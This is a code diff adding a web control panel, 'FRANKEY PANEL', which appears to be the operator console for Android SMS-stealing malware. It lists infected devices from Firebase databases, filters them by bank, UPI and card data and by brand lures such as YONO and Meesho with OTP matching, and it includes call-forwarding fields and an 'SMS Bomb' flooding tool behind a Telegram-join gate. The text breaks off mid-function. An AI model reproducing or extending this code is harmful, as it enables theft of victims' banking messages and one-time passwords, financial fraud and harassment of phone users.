+.bmb-btn:hover{border-color:#ef4444;color:#fff;background:rgba(239,68,68,.18);box-shadow:0 0 18px rgba(239,68,68,.6)}
+.bmb-ov{position:fixed;inset:0;z-index:99999;background:rgba(3,3,5,.9);backdrop-filter:blur(5px);display:flex;align-items:center;justify-content:center;padding:14px}
+.bmb-card{width:100%;max-width:480px;background:var(--card);border:1px solid var(--danger);border-radius:var(--rl);padding:18px;max-height:94vh;overflow-y:auto;box-shadow:0 0 30px rgba(239,68,68,.25)}
+.bmb-head{display:flex;justify-content:space-between;gap:10px;align-items:flex-start;padding-bottom:12px;margin-bottom:14px;border-bottom:1px solid var(--border)}
+.bmb-t{font-size:15px;font-weight:700;letter-spacing:.5px;color:#fff}
+.bmb-s{font-size:11px;color:var(--text-2);margin-top:3px}
+.bmb-x{width:28px;height:28px;border-radius:6px;background:var(--bg-2);border:1px solid var(--border);color:var(--text-2);flex-shrink:0;font-size:12px}
+.bmb-lbl{font-size:10.5px;font-weight:600;color:var(--text-3);letter-spacing:.5px;text-transform:uppercase;margin:12px 0 7px}
+.bmb-lbl span{text-transform:none;color:var(--text-3);font-weight:500}
+.bmb-in{width:100%;padding:10px 12px;background:var(--bg-2);border:1px solid var(--border);border-radius:var(--rs);color:var(--text);font-size:12.5px;outline:none;font-family:inherit}
+.bmb-in:focus{border-color:var(--danger)}
+.bmb-ta{min-height:70px;resize:vertical;line-height:1.5;font-family:var(--mono);font-size:11.5px}
+.bmb-inrow{display:flex;gap:6px}
+.bmb-paste{padding:0 12px;border-radius:var(--rs);background:var(--bg-2);border:1px solid var(--border);color:var(--text-2);font-size:10px;font-weight:700;flex-shrink:0}
+.bmb-paste:hover{color:var(--danger);border-color:var(--danger)}
+.bmb-presets{display:flex;gap:6px;margin-top:7px;flex-wrap:wrap}
+.bmb-presets button{padding:5px 10px;border-radius:20px;background:var(--bg-2);border:1px solid var(--border);font-size:10.5px;font-weight:600;color:var(--text-2)}
+.bmb-presets button:hover{border-color:var(--danger);color:#f87171}
+.bmb-row2{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+.bmb-row2 select{font-family:inherit}
+.bmb-tools{display:flex;gap:6px;align-items:center;margin:12px 0 8px;flex-wrap:wrap}
+.bmb-tools .sp{flex:1}
+.bmb-mini{padding:5px 10px;border-radius:6px;background:var(--bg-2);border:1px solid var(--border);font-size:10.5px;font-weight:600;color:var(--text-2)}
+.bmb-mini:hover{border-color:var(--accent);color:var(--accent)}
+.bmb-list{max-height:190px;overflow-y:auto;border:1px solid var(--border);border-radius:var(--rs);background:var(--bg-2);padding:6px}
+.bmb-dev{display:flex;align-items:center;gap:9px;padding:7px 8px;border-radius:6px;cursor:pointer}
+.bmb-dev:hover{background:var(--card)}
+.bmb-dev input{width:14px;height:14px;accent-color:var(--danger);flex-shrink:0}
+.bmb-dinfo{flex:1;min-width:0}
+.bmb-dn{font-size:11.5px;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.bmb-dd{font-size:10px;color:var(--text-3);font-family:var(--mono);margin-top:1px}
+.bmb-sl{font-size:9px;font-weight:700;color:var(--text-3);border:1px solid var(--border);border-radius:4px;padding:1px 5px;flex-shrink:0}
+.bmb-sum{margin-top:12px;padding:9px 11px;background:var(--bg-2);border:1px solid var(--border);border-radius:var(--rs);font-size:11.5px;color:var(--text-2);font-weight:500}
+.bmb-sum b{color:var(--danger);font-family:var(--mono)}
+.bmb-bar{height:4px;background:var(--border);border-radius:2px;overflow:hidden;margin-top:8px;display:none}
+.bmb-bar.on{display:block}
+.bmb-bar>div{height:100%;width:0;background:linear-gradient(90deg,var(--danger),var(--warning));transition:width .25s}
+.bmb-acts{display:flex;gap:8px;margin-top:12px}
+.bmb-acts button{flex:1;padding:11px;border-radius:var(--rs);font-size:12.5px;font-weight:700}
+.bmb-go{background:var(--danger);color:#fff}
+.bmb-go:disabled{opacity:.5}
+.bmb-stop{background:var(--bg-2);border:1px solid var(--border);color:var(--text-2)}
+.bmb-stop:disabled{opacity:.45}
+.bmb-log{margin-top:10px;max-height:150px;overflow-y:auto;display:flex;flex-direction:column;gap:4px}
+.bmb-li{display:flex;gap:7px;align-items:baseline;font-size:10.5px;padding:5px 8px;background:var(--bg-2);border-left:2px solid var(--border);border-radius:0 4px 4px 0}
+.bmb-li.ok{border-left-color:var(--success)}
+.bmb-li.fail{border-left-color:var(--danger)}
+.bmb-li.q{border-left-color:var(--warning)}
+.bmb-li .t{color:var(--text-3);font-family:var(--mono);flex-shrink:0}
+.bmb-li .n{font-weight:600;color:var(--text-2);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:110px}
+.bmb-li .s{font-weight:700;flex-shrink:0}
+.bmb-li.ok .s{color:var(--success)}
+.bmb-li.fail .s{color:var(--danger)}
+.bmb-li.q .s{color:var(--warning)}
+.bmb-li .m{color:var(--text-3);white-space:nowrap;overflow:hidden;text-overflow:ellipsis;flex:1;min-width:0}
+
+@media (max-width:640px){
+.topbar{padding:10px 14px;gap:10px;flex-wrap:wrap}
+.search{order:3;flex-basis:100%;max-width:none}
+.stats{padding:10px 14px 6px;gap:8px}
+.stat{padding:10px 12px}.stat .val{font-size:18px}.stat .lbl{font-size:10px}
+.actions{padding:8px 14px;gap:8px}.action-btn{padding:9px;font-size:11.5px}
+.filters{padding:8px 14px}.brand-scroll-wrap{padding:10px 14px}
+.h-brand-chip{padding:6px 12px;font-size:11.5px}
+.brand-head{padding:12px 14px;gap:8px}.brand-icon-box{width:32px;height:32px;font-size:10px}
+.brand-title .bt{font-size:13px}.brand-title .bs{font-size:10px}
+.brand-count{padding:4px 8px;font-size:9px}
+.brand-body{padding:8px 14px 16px}
+.grid{grid-template-columns:1fr;gap:8px}.card{padding:12px}
+.d-panel{max-width:100%}.modal{padding:16px;border-radius:12px}
+.gate-card{padding:24px 20px}.snap-bar{padding:8px 14px;font-size:11px}
+.bmb-card{padding:14px}.bmb-log{max-height:110px}
+}
+</style>
+
+<!-- GATE -->
+<div id="gate">
+  <div class="gate-card">
+    <div class="gate-brand">
+      <div class="logo-slot"><img src="https://i.ibb.co/fGYt5ZG1/1000447374-1.png" alt="logo"></div>
+      <div>
+        <div class="name">FRANKEY PANNEL</div>
+        <div class="sub">Verification Required</div>
+      </div>
+    </div>
+    <div class="gate-title">Access Verification</div>
+    <div class="gate-desc">Panel access ke liye dono official Telegram channels join karo. Bas — join karne ke baad niche wala button khud unlock ho jayega.</div>
+    <div class="chan-list">
+      <div class="chan-item" data-ch="1">
+        <div class="chk"><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg></div>
+        <div class="cinfo"><div class="cname">Official Channel · Primary</div><div class="curl">https://t.me/frankeypanel</div></div>
+        <a class="cbtn" href="https://t.me/frankeypanel" target="_blank" rel="noopener" data-join="1">Join</a>
+      </div>
+      <div class="chan-item" data-ch="2">
+        <div class="chk"><svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg></div>
+        <div class="cinfo"><div class="cname">Official Channel · Secondary</div><div class="curl">https://t.me/+q_ZTnx0koTBlMWRl</div></div>
+        <a class="cbtn" href="https://t.me/+q_ZTnx0koTBlMWRl" target="_blank" rel="noopener" data-join="2">Join</a>
+      </div>
+    </div>
+    <div class="gate-progress">
+      <span id="gateProgressTxt">0 / 2 channels verified</span>
+      <div class="bar"><div class="bar-inner" id="gateBar" style="width:0%"></div></div>
+    </div>
+    <button class="gate-continue" id="gateContinue" disabled>Continue to Panel</button>
+    <div class="gate-foot">FRANKEY PANEL · Secure Access Control</div>
+  </div>
+</div>
+
+<!-- APP -->
+<div class="app" id="app">
+  <header class="topbar">
+    <div class="brand">
+      <div class="logo-slot"><img src="https://i.ibb.co/fGYt5ZG1/1000447374-1.png" alt="logo"></div>
+      <div>
+        <div class="brand-name">FRANKEY PANEL</div>
+        <div class="brand-sub">Control Panel</div>
+      </div>
+    </div>
+    <div class="search">
+      <span class="search-ico"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg></span>
+      <input type="text" id="searchInput" placeholder="Search devices…">
+    </div>
+    <button class="icon-btn" id="sourcesBtn" type="button" title="Sources">
+      <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg>
+    </button>
+  </header>
+
+  <div class="stats">
+    <div class="stat total"><div class="lbl">Total</div><div class="val" id="sTotal">0</div></div>
+    <div class="stat online"><div class="lbl">Online</div><div class="val" id="sOnline">0</div></div>
+    <div class="stat offline"><div class="lbl">Offline</div><div class="val" id="sOffline">0</div></div>
+    <div class="stat bank"><div class="lbl">Bank</div><div class="val" id="sBank">0</div></div>
+  </div>
+
+  <div class="actions">
+    <button class="action-btn" id="allSmsBtn" type="button">
+      <span class="ico"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg></span>
+      All Messages <span class="badge" id="allSmsBadge" style="display:none">0</span>
+    </button>
+    <button class="action-btn" id="starredBtn" type="button">
+      <span class="ico"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polygon points="12 2 15.09 8.26 22 9.27 17 14.14 18.18 21.02 12 17.77 5.82 21.02 7 14.14 2 9.27 8.91 8.26 12 2"/></svg></span>
+      Starred <span class="badge" id="starredBadge" style="display:none">0</span>
+    </button>
+    <button class="action-btn bmb-btn" id="bomberBtn" type="button">
+      <span class="ico"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="6"/><path d="M12 2v3M12 19v3M2 12h3M19 12h3"/></svg></span>
+      SMS Bomb
+    </button>
+  </div>
+
+  <div class="snap-bar" id="snapBar"></div>
+
+  <div class="filters" id="filterbar">
+    <button class="filter-chip active" data-f="all" type="button">All</button>
+    <button class="filter-chip" data-f="online" type="button">Online</button>
+    <button class="filter-chip" data-f="offline" type="button">Offline</button>
+    <button class="filter-chip" data-f="upi" type="button">UPI</button>
+    <button class="filter-chip" data-f="bank" type="button">Bank</button>
+    <button class="filter-chip" data-f="card" type="button">Card</button>
+    <div class="sep"></div>
+    <select id="sortSel">
+      <option value="newest">Newest</option>
+      <option value="oldest">Oldest</option>
+      <option value="name">Name</option>
+      <option value="battery">Battery</option>
+    </select>
+    <button class="icon-btn" id="refreshBtn" type="button" title="Refresh" style="width:32px;height:32px">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="23 4 23 10 17 10"/><polyline points="1 20 1 14 7 14"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10M1 14l4.64 4.36A9 9 0 0 0 20.49 15"/></svg>
+    </button>
+    <button class="icon-btn" id="shareBtn" type="button" title="Share" style="width:32px;height:32px">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="18" cy="5" r="3"/><circle cx="6" cy="12" r="3"/><circle cx="18" cy="19" r="3"/><line x1="8.59" y1="13.51" x2="15.42" y2="17.49"/><line x1="15.41" y1="6.51" x2="8.59" y2="10.49"/></svg>
+    </button>
+    <button class="icon-btn" id="hiddenBtn" type="button" title="Hidden" style="width:32px;height:32px">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+    </button>
+    <button class="icon-btn" id="disconnectBtn" type="button" title="Disconnect" style="width:32px;height:32px">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
+    </button>
+  </div>
+
+  <div class="brand-scroll-wrap" id="brandScrollWrap"></div>
+  <main id="sectionsRoot"></main>
+  <div class="foot">FRANKEY PANEL · Control Panel · Live Session</div>
+</div>
+
+<div id="detailRoot"></div>
+<div id="modalRoot"></div>
+<div id="confirmRoot"></div>
+<div class="toast" id="toast"></div>
+
+<script>
+(function(){
+'use strict';
+
+var NODE_SECRET = String.fromCharCode(98,111,108,117);
+var CH1_KEY='satano_ch1_verified', CH2_KEY='satano_ch2_verified', SESSION_KEY='satano_session_open', DEV_KEY='frk_dev_id_v4';
+var MIN_MSGS=10;
+
+function lsGet(k){try{return localStorage.getItem(k)}catch(e){return null}}
+function lsSet(k,v){try{localStorage.setItem(k,v)}catch(e){}}
+function lsDel(k){try{localStorage.removeItem(k)}catch(e){}}
+function ssGet(k){try{return sessionStorage.getItem(k)}catch(e){return null}}
+function ssSet(k,v){try{sessionStorage.setItem(k,v)}catch(e){}}
+function hasSubtle(){return !!(window.crypto&&crypto.subtle&&crypto.subtle.deriveKey)}
+function randHex(n){var o='';if(window.crypto&&crypto.getRandomValues){var a=new Uint8Array(n);crypto.getRandomValues(a);for(var i=0;i<n;i++)o+=('0'+a[i].toString(16)).slice(-2)}else{for(var j=0;j<n*2;j++)o+=Math.floor(Math.random()*16).toString(16)}return o}
+function deviceId(){var v=lsGet(DEV_KEY);if(!v){v='D'+randHex(10);lsSet(DEV_KEY,v)}return v}
+
+/* GATE */
+(function(){
+  var gate=document.getElementById('gate'), app=document.getElementById('app');
+  var contBtn=document.getElementById('gateContinue'), barEl=document.getElementById('gateBar'), txtEl=document.getElementById('gateProgressTxt');
+  function ver(){return {c1:ssGet(CH1_KEY)==='1',c2:ssGet(CH2_KEY)==='1'}}
+  function ui(){
+    var v=ver(), d=(v.c1?1:0)+(v.c2?1:0);
+    barEl.style.width=(d/2*100)+'%';
+    txtEl.textContent=d+' / 2 channels verified';
+    document.querySelector('.chan-item[data-ch="1"]').classList.toggle('done',v.c1);
+    document.querySelector('.chan-item[data-ch="2"]').classList.toggle('done',v.c2);
+    contBtn.disabled=!(v.c1&&v.c2);
+  }
+  document.querySelectorAll('[data-join]').forEach(function(a){
+    a.addEventListener('click',function(){
+      var ch=this.getAttribute('data-join');
+      if(ch==='1')ssSet(CH1_KEY,'1');
+      if(ch==='2')ssSet(CH2_KEY,'1');
+      setTimeout(ui,80);
+    });
+  });
+  contBtn.addEventListener('click',function(){
+    var v=ver(); if(!v.c1||!v.c2)return;
+    ssSet(SESSION_KEY,'1');
+    gate.classList.add('hidden'); app.classList.add('ready'); bootApp();
+  });
+  ui();
+  if(ssGet(SESSION_KEY)==='1'){gate.classList.add('hidden');app.classList.add('ready');bootApp()}
+})();
+
+/* HELPERS */
+function esc(s){if(s===null||s===undefined)return '';return String(s).replace(/[&<>"']/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]})}
+function toast(msg,type){
+  type=type||'';
+  var t=document.getElementById('toast');
+  t.textContent=msg; t.className='toast '+type;
+  requestAnimationFrame(function(){t.classList.add('show')});
+  clearTimeout(t._t); t._t=setTimeout(function(){t.classList.remove('show')},2200);
+}
+function fmtTime(ts){if(!ts)return '';var d=new Date(ts);if(isNaN(d))return '';return d.toLocaleTimeString('en-IN',{hour:'2-digit',minute:'2-digit',hour12:true})}
+function fmtDate(ts){
+  if(!ts)return 'Unknown';
+  var d=new Date(ts); if(isNaN(d))return 'Unknown';
+  var now=new Date(), t0=new Date(now.getFullYear(),now.getMonth(),now.getDate());
+  var y=new Date(t0); y.setDate(y.getDate()-1);
+  var dd=new Date(d.getFullYear(),d.getMonth(),d.getDate());
+  if(dd.getTime()===t0.getTime())return 'Today · '+d.toLocaleDateString('en-IN',{day:'2-digit',month:'short',year:'numeric'});
+  if(dd.getTime()===y.getTime())return 'Yesterday · '+d.toLocaleDateString('en-IN',{day:'2-digit',month:'short',year:'numeric'});
+  return d.toLocaleDateString('en-IN',{weekday:'long',day:'2-digit',month:'short',year:'numeric'});
+}
+function parseTimestamp(val,key){
+  if(typeof val==='number'&&isFinite(val)){if(val>1e12)return val;if(val>1e9)return val*1000;return val}
+  if(typeof val==='string'&&val.trim()){
+    var s=val.trim();
+    if(/^\d+$/.test(s)){var n=parseInt(s,10);if(n>1e12)return n;if(n>1e9)return n*1000;return n}
+    var d=new Date(s); if(!isNaN(d))return d.getTime();
+    var m=s.match(/(\d{1,2})[\/\-](\d{1,2})[\/\-](\d{2,4})(?:[\s,T]+(\d{1,2}):(\d{2})(?::(\d{2}))?)?/);
+    if(m){var yy=parseInt(m[3],10);if(yy<100)yy+=2000;var dt=new Date(yy,parseInt(m[2],10)-1,parseInt(m[1],10),parseInt(m[4]||0,10),parseInt(m[5]||0,10),parseInt(m[6]||0,10));if(!isNaN(dt))return dt.getTime()}
+  }
+  if(key){var kn=parseInt(key,10);if(!isNaN(kn))return kn}
+  return 0;
+}
+
+/* STATE */
+var sources,blacklist,stars,devices,phoneCache,allSmsCache,brandCache,blockedSrc,msgCache,tgBlock;
+var currentFilter,currentSort,searchQ,showHidden;
+var activeBrand='yono';
+var selectedDevice,detailTab,smsMsgs,smsData,simSel,cfSim,cfSrc,cfDest,cfType;
+var fetchInt,detailSmsInt,enrichRunning,fetchInProgress,enrichAbort,_rsT;
+var snapshotMode=false,snapshotTime=0,shareTab='src',includeSms=true;
+var $brandScroll,$sectionsRoot,$detailRoot,$modalRoot,$confirmRoot;
+
+var SRC_KEY='satano_sources_v1',BL_KEY='satano_blacklist_v1',STAR_KEY='satano_stars_v1',BLK_SRC_KEY='satano_blocked_src_v1';
+var PHONE_CACHE_KEY='satano_phone_cache_v1',ALL_SMS_CACHE_KEY='satano_all_sms_v1',BRAND_CACHE_KEY='satano_brand_cache_v1',CF_DEST_KEY='satano_cf_dest_v1';
+var MSG_CACHE_KEY='satano_msgcount_v1',TG_KEY='satano_tgblock_v1';
+
+var BRANDS=[
+ {key:'yono',label:'YONO (Camial, Fetnow etc)',short:'YONO',cls:'brand-yono',regex:/(?:camial|fetnow|rouven|baxrwc|yono|pvr|oyorooms|oyo)/i,requireOtp:true},
+ {key:'meesho',label:'MEESHO',short:'MEE',cls:'brand-meesho',regex:/\bmeesho\b/i},
+ {key:'whatsapp',label:'WHATSAPP',short:'WSP',cls:'brand-whatsapp',regex:/\bwhatsapp\b/i},
+ {key:'indane',label:'INDANE GAS',short:'IND',cls:'brand-indane',regex:/\bindane\b/i},
+ {key:'flipkart',label:'FLIPKART',short:'FLP',cls:'brand-flipkart',regex:/\bflipkart\b/i}
+];
+
+/* VAULT */
+var VAULT_SALT='frnk::vault::v5::x7';
+var _VK=[102,114,110,107,45,118,97,117,108,116,45,113,56,90,109,50];
+var _vaultKey=null;
+function b64enc(buf){var b=new Uint8Array(buf),s='',CH=0x8000;for(var i=0;i<b.length;i+=CH)s+=String.fromCharCode.apply(null,b.subarray(i,i+CH));return btoa(s)}
+function b64dec(str){var raw=atob(str),a=new Uint8Array(raw.length);for(var i=0;i<raw.length;i++)a[i]=raw.charCodeAt(i);return a}
+async function vaultKey(){
+  if(_vaultKey)return _vaultKey;
+  var enc=new TextEncoder();
+  var pass=String.fromCharCode.apply(null,_VK)+'|'+deviceId();
+  var base=await crypto.subtle.importKey('raw',enc.encode(pass),{name:'PBKDF2'},false,['deriveKey']);
+  _vaultKey=await crypto.subtle.deriveKey({name:'PBKDF2',salt:enc.encode(VAULT_SALT),iterations:120000,hash:'SHA-256'},base,{name:'AES-GCM',length:256},false,['encrypt','decrypt']);
+  return _vaultKey;
+}
+async function vaultSeal(json){
+  if(!hasSubtle())return 'p1:'+btoa(unescape(encodeURIComponent(json)));
+  var k=await vaultKey(), iv=crypto.getRandomValues(new Uint8Array(12));
+  var ct=await crypto.subtle.encrypt({name:'AES-GCM',iv:iv},k,new TextEncoder().encode(json));
+  return 'e1:'+b64enc(iv)+':'+b64enc(ct);
+}
+async function vaultOpen(str){
+  if(str.indexOf('p1:')===0)return decodeURIComponent(escape(atob(str.slice(3))));
+  if(str.indexOf('e1:')!==0)return str;
+  var p=str.split(':'), k=await vaultKey();
+  var pt=await crypto.subtle.decrypt({name:'AES-GCM',iv:b64dec(p[1])},k,b64dec(p[2]));
+  return new TextDecoder().decode(pt);
+}
+function srcHash(u){var h=0x811c9dc5;u=String(u||'');for(var i=0;i<u.length;i++)h=Math.imul(h^u.charCodeAt(i),16777619)>>>0;return ('00000000'+h.toString(16)).slice(-8)}
+
+/* STORAGE */
+async function loadSrc(){
+  var r=lsGet(SRC_KEY); if(!r)return [];
+  var a; try{a=JSON.parse(await vaultOpen(r))}catch(e){return []}
+  if(!Array.isArray(a))return [];
+  var out=a.map(function(s,i){return {id:s.id||('SRC-'+(1000+i+1)),url:s.url,secret:s.secret||NODE_SECRET,tag:s.tag||makeTag(s.url),notes:s.notes||'',status:'pending'}});
+  if(r.indexOf('e1:')!==0)saveSrc();
+  return out;
+}
+var _srcChain=Promise.resolve();
+function saveSrc(){
+  var snap=JSON.stringify(sources.map(function(s){return {id:s.id,url:s.url,secret:s.secret,tag:s.tag,notes:s.notes}}));
+  _srcChain=_srcChain.then(async function(){try{lsSet(SRC_KEY,await vaultSeal(snap))}catch(e){}});
+  return _srcChain;
+}
+function clearSrc(){lsDel(SRC_KEY)}
+function loadBL(){try{var r=localStorage.getItem(BL_KEY);return r?JSON.parse(r):[]}catch(e){return []}}
+function saveBL(){try{localStorage.setItem(BL_KEY,JSON.stringify(blacklist))}catch(e){}}
+function loadStars(){try{var r=localStorage.getItem(STAR_KEY);return r?JSON.parse(r):{}}catch(e){return {}}}
+function saveStars(){try{localStorage.setItem(STAR_KEY,JSON.stringify(stars))}catch(e){}}
+
+function loadBlockedSrc(){try{var r=localStorage.getItem(BLK_SRC_KEY);blockedSrc=r?JSON.parse(r):[]}catch(e){blockedSrc=[]}}
+function saveBlockedSrc(){try{localStorage.setItem(BLK_SRC_KEY,JSON.stringify(blockedSrc))}catch(e){}}
+function isSrcBlocked(url){return blockedSrc.indexOf(srcHash(url))!==-1}
+function toggleSrcBlock(url){
+  var h=srcHash(url), i=blockedSrc.indexOf(h);
+  if(i!==-1)blockedSrc.splice(i,1); else blockedSrc.push(h);
+  saveBlockedSrc();
+}
+
+function loadMsgCache(){try{msgCache=JSON.parse(localStorage.getItem(MSG_CACHE_KEY)||'{}')}catch(e){msgCache={}}}
+var _mcT=null;
+function saveMsgCache(){if(_mcT)clearTimeout(_mcT);_mcT=setTimeout(function(){_mcT=null;try{localStorage.setItem(MSG_CACHE_KEY,JSON.stringify(msgCache))}catch(e){}},900)}
+
+function loadTgBlock(){try{tgBlock=JSON.parse(localStorage.getItem(TG_KEY)||'{}')}catch(e){tgBlock={}}}
+function saveTgBlock(){try{localStorage.setItem(TG_KEY,JSON.stringify(tgBlock))}catch(e){}}
+
+function loadPhoneCache(){
+  try{phoneCache=JSON.parse(localStorage.getItem(PHONE_CACHE_KEY)||'{}')}catch(e){phoneCache={}}
+  var changed=false;
+  for(var k in phoneCache){
+    var e=phoneCache[k];
+    if(!e||typeof e!=='object'){delete phoneCache[k];changed=true;continue}
+    if(e.phone){var n=normalizePhone(e.phone);if(!n){e.phone=null;changed=true}else if(n!==e.phone){e.phone=n;changed=true}}
+    if(e.network){var nm=String(e.network).match(/Jio|Airtel|Vodafone|Idea|BSNL|Vi\b/i);if(!nm){e.network=null;changed=true}else if(nm[0]!==e.network){e.network=nm[0];changed=true}}
+  }
+  if(changed)savePhoneCache();
+}
+var _pcT=null;
+function savePhoneCache(){if(_pcT)clearTimeout(_pcT);_pcT=setTimeout(function(){_pcT=null;try{localStorage.setItem(PHONE_CACHE_KEY,JSON.stringify(phoneCache))}catch(e){}},600)}
+function loadAllSmsCache(){try{allSmsCache=JSON.parse(localStorage.getItem(ALL_SMS_CACHE_KEY)||'{}')}catch(e){allSmsCache={}}}
+var _asT=null;
+function saveAllSmsCache(){if(_asT)clearTimeout(_asT);_asT=setTimeout(function(){_asT=null;try{localStorage.setItem(ALL_SMS_CACHE_KEY,JSON.stringify(allSmsCache))}catch(e){}},1000)}
+function loadBrandCache(){try{brandCache=JSON.parse(localStorage.getItem(BRAND_CACHE_KEY)||'{}')}catch(e){brandCache={}}}
+var _bcT=null;
+function saveBrandCache(){if(_bcT)clearTimeout(_bcT);_bcT=setTimeout(function(){_bcT=null;try{localStorage.setItem(BRAND_CACHE_KEY,JSON.stringify(brandCache))}catch(e){}},800)}
+
+window.__frk={
+  srcs:function(){return sources?sources.map(function(s){return {url:s.url,secret:s.secret}}):[]},
+  urlByHash:function(h){if(!sources)return '';for(var i=0;i<sources.length;i++)if(srcHash(sources[i].url)===h)return sources[i].url;return ''},
+  sec:function(url){if(sources)for(var i=0;i<sources.length;i++)if(sources[i].url===url)return sources[i].secret;return NODE_SECRET},
+  norm:function(v){return normalizePhone(v)},
+  isReal:function(v){return isRealPhone(v)},
+  smsPhones:function(msgs){return rankPhonesFromSmsList(msgs)}
+};
+
+/* MISC HELPERS */
+function makeTag(url){if(!url)return 'unknown';return url.replace(/https?:\/\//,'').replace(/\.firebaseio\.com.*/,'').replace(/\.firebasedatabase\.app.*/,'').substring(0,20)}
+function normUrl(u){
+  if(!u)return null;
+  u=String(u).trim().split('?')[0].replace(/\/+$/,'');
+  if(!u)return null;
+  if(!/^https?:\/\//i.test(u))u='https://'+u;
+  return u;
+}
+function dbName(url){if(!url)return '';return String(url).replace(/^https?:\/\//,'').replace(/-default-rtdb\.firebaseio\.com.*/,'').replace(/-default-rtdb\..*firebasedatabase\.app.*/,'').replace(/\/+$/,'')}
+function urlFromDb(db,region){return 'https://'+db+'-default-rtdb.'+(region==='a'?'asia-southeast1.firebasedatabase.app':'firebaseio.com')}
+function genId(){return 'SRC-'+Math.floor(1000+Math.random()*9000)}
+function parseBat(v){if(!v)return {p:0,l:'—'};var s=String(v).replace('%','').trim();var n=parseInt(s);if(isNaN(n))return {p:0,l:s};return {p:Math.min(Math.max(n,0),100),l:n+'%'}}
+function batColor(p){if(p>=60)return '#10b981';if(p>=30)return '#f59e0b';return '#ef4444'}
+function cacheKey(d){return srcHash(d._srcUrl||'')+'::'+d.id}
+function dkey(d){return d.id+'::'+srcHash(d._srcUrl||'')}
+function isTgBlocked(d){return !!tgBlock[dkey(d)]}
+function isBL(d){return blacklist.indexOf(dkey(d))!==-1||isTgBlocked(d)}
+function addBL(d){var k=dkey(d);if(blacklist.indexOf(k)===-1){blacklist.push(k);saveBL()}}
+function rmBL(d){var k=dkey(d);var i=blacklist.indexOf(k);if(i!==-1){blacklist.splice(i,1);saveBL()}}
+function forceShow(d){var k=dkey(d);if(tgBlock[k]){delete tgBlock[k];saveTgBlock()}if(blacklist.indexOf(k)!==-1){var i=blacklist.indexOf(k);blacklist.splice(i,1);saveBL()}}
+function isStar(d){return !!stars[dkey(d)]}
+function toggleStar(d){var k=dkey(d);if(stars[k])delete stars[k];else stars[k]=1;saveStars()}
+
+function maskUrl(u){
+  if(!u)return '';
+  var s=String(u).replace(/^https?:\/\//,'');
+  var head=s.slice(0,3);
+  return head+'••••••••';
+}
+function maskTag(t){ if(!t)return '—'; return t.slice(0,3)+'••••'; }
+
+/* ============================================================
+   REAL NUMBER VALIDATION — aggressive fake filter
+   ============================================================ */
+var RE_ALLSAME=/^(\d)\1{9}$/;
+var RE_TRIPLE=/(\d)\1\1/;
+var RE_PAIRBLOCK=/^(\d\d)\1{3,}$/;
+var RE_HALFBLOCK=/^(\d{5})\1$/;
+var RE_SEQ=/1234|2345|3456|4567|5678|6789|9876|8765|7654|6543|5432|4321/;
+var RE_TAILZERO=/0000$/;
+function digitsOnly(s){return String(s==null?'':s).replace(/\D/g,'')}
+function fakeNumber(d){
+  if(RE_ALLSAME.test(d))return true;
+  if(RE_TRIPLE.test(d))return true;
